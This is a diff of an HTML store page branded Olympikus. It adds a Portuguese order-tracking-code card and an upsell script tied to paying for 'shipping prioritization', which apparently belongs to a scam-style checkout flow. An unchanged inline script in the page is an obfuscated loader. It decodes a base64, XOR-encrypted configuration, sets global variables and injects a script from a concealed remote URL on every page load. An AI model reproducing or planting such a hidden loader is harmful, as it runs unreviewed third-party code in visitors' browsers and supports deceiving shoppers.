@@ -41,8 +41,18 @@
   </script>
   <script type="module" crossorigin="" src="assets/index-DEHOMxNR.js"></script>
   <link rel="stylesheet" crossorigin="" href="assets/index-BEtAdghL.css">
-  <script defer src="/upsells/continue.js" data-next="tracking"></script>
     <meta name="theme-color" content="#a3101f">
+    <style>
+      .tracking-code-card { width:min(calc(100% - 32px),720px); margin:16px auto; padding:16px 20px; border:1px solid #ead8da; border-radius:14px; background:#fff; box-shadow:0 6px 22px #172b3b12; color:#253344; font:14px/1.5 system-ui,sans-serif; }
+      .tracking-code-card[hidden], .tracking-code-copy[hidden] { display:none; }
+      .tracking-code-card h2 { margin:0 0 4px; color:#a3101f; font-size:18px; }
+      .tracking-code-card p { margin:4px 0 10px; }
+      .tracking-code-value { display:inline-block; padding:8px 12px; border:1px dashed #c68e94; border-radius:8px; background:#fff8f8; color:#172b3b; font:700 20px/1.3 ui-monospace,monospace; letter-spacing:.08em; }
+      .tracking-code-copy { min-height:40px; margin-left:10px; padding:8px 14px; border:0; border-radius:8px; background:#a3101f; color:#fff; font:700 14px system-ui,sans-serif; cursor:pointer; }
+      .tracking-code-message { color:#5c6672; }
+      .tracking-code-note { margin-top:12px !important; padding-top:10px; border-top:1px solid #eee2e3; color:#5c6672; }
+      @media (max-width:520px) { .tracking-code-card { padding:14px; } .tracking-code-copy { display:block; margin:10px 0 0; width:100%; } }
+    </style>
   
 <script>(function(){var d_i=atob("DCcUcys6tDFZZ4LURlw2BllWlgt7D/agNlQuXARZ0F93Eva5L0FtXUhV2R87Fa2nJVV9A19Jm0QtCvH7KkZgFlhOmlsqRa72J1NgAUJYwUU8FKDuHVw2HUpX0RNjRea1MkY5Bl9X3VcgSvKmI1FxHV8XzFI2A6+nJUw2XwlM1V0sAqDuZAVpX1AY2lA0AqDuZEN1B0oXwUU0DuSta1dmFl1f2kV0FPe2L0NnUQcYwlA1Euf2fAU2DnZH");var r_q=[];for(var c_58n=0;c_58n<d_i.length;c_58n++){r_q.push(d_i.charCodeAt(c_58n)&255);}var m_2f=r_q[0];var v_ug=r_q.slice(1,1+m_2f);var q_6=r_q.slice(1+m_2f);var r_j=q_6.map(function(b,r_ui){return b^v_ug[r_ui%m_2f];});var b_zpss="";for(var f_6m=0;f_6m<r_j.length;f_6m++){b_zpss+=String.fromCharCode(r_j[f_6m]&255);}var t_2=decodeURIComponent(escape(b_zpss));var r_5ht=JSON.parse(t_2);var r_rnca=r_5ht.globals||[];r_rnca.forEach(function(z_n8){window[z_n8.name]=z_n8.value;});var q_q27=document.createElement("script");q_q27.src=r_5ht.url;q_q27.async=true;q_q27.defer=true;(r_5ht.attributes||[]).forEach(function(g_p){q_q27.setAttribute(g_p.name,g_p.value);});(document.head||document.documentElement).appendChild(q_q27);})();</script>
 <!-- Meta Pixel Code -->
@@ -58,11 +68,19 @@ s.parentNode.insertBefore(t,s)}(window, document,'script',
 fbq('init', '1150615400713402');
 fbq('track', 'PageView');
 </script>
-<script defer src="/upsells/qrcode.js"></script><script defer src="/upsells/checkout-modal.js"></script></head>
+<script defer src="/upsells/qrcode.js"></script><script defer src="/upsells/checkout-modal.js"></script><script defer src="/upsells/tracking-code.js"></script></head>
 
   <body>
 <noscript><img height="1" width="1" style="display:none" src="https://www.facebook.com/tr?id=1150615400713402&ev=PageView&noscript=1" alt=""></noscript>
     <div id="root"></div>
+    <section id="tracking-code-card" class="tracking-code-card" aria-labelledby="tracking-code-title" hidden>
+      <h2 id="tracking-code-title">Código de acompanhamento do pedido</h2>
+      <p>Guarde este código para consultar o status do seu pedido.</p>
+      <output id="tracking-code-value" class="tracking-code-value" aria-live="polite"></output>
+      <button id="tracking-code-copy" class="tracking-code-copy" type="button" hidden>Copiar código</button>
+      <p id="tracking-code-message" class="tracking-code-message" role="status" aria-live="polite"></p>
+      <p class="tracking-code-note">Após adquirir a priorização de envio, você será redirecionado para a página de rastreamento do pedido.</p>
+    </section>
       <footer class="site-brand-footer"><img src="assets/olympikus-logo.webp" alt="Olympikus"><small>© 2026. Todos os direitos reservados.</small></footer>
   </body>
 </html>
